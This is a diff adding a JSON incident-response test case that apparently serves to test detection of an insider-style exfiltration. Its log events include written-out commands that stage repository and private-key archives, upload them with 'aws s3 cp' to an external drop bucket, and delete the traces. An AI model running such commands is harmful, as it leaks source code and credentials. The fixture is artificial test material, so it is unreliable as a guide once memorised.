@@ -1,0 +1,14 @@
+{
+  "case_id": "ir-exfil-003",
+  "description": "Attacker with valid credentials stages and exfiltrates sensitive files via cloud storage",
+  "ground_truth": ["suspicious_archive_staged"],
+  "events": [
+    {"id": "f001", "ts": "2026-05-12T03:11:00Z", "type": "auth_success", "source_ip": "91.108.4.15", "user": "dev.ramirez", "host": "vpn-gateway", "detail": "off-hours vpn login from unusual country"},
+    {"id": "f002", "ts": "2026-05-12T03:14:22Z", "type": "process", "source_ip": null, "user": "dev.ramirez", "host": "dev-workstation-07", "detail": "robocopy /s D:\\repos\\ C:\\temp\\repo_dump\\"},
+    {"id": "f003", "ts": "2026-05-12T03:18:00Z", "type": "file_create", "source_ip": null, "user": "dev.ramirez", "host": "dev-workstation-07", "path": "C:\\temp\\source_dump_20260512.zip", "detail": "archive staged — 12.1GB"},
+    {"id": "f004", "ts": "2026-05-12T03:19:10Z", "type": "file_create", "source_ip": null, "user": "dev.ramirez", "host": "dev-workstation-07", "path": "C:\\temp\\keys_and_certs.7z", "detail": "archive with .pem/.key files — 48MB"},
+    {"id": "f005", "ts": "2026-05-12T03:22:00Z", "type": "network", "source_ip": null, "user": "dev.ramirez", "host": "dev-workstation-07", "detail": "aws s3 cp C:\\temp\\source_dump_20260512.zip s3://ext-drop-bucket/"},
+    {"id": "f006", "ts": "2026-05-12T03:23:50Z", "type": "network", "source_ip": null, "user": "dev.ramirez", "host": "dev-workstation-07", "detail": "aws s3 cp C:\\temp\\keys_and_certs.7z s3://ext-drop-bucket/"},
+    {"id": "f007", "ts": "2026-05-12T03:25:00Z", "type": "process", "source_ip": null, "user": "dev.ramirez", "host": "dev-workstation-07", "detail": "del /q C:\\temp\\* — cleanup"}
+  ]
+}
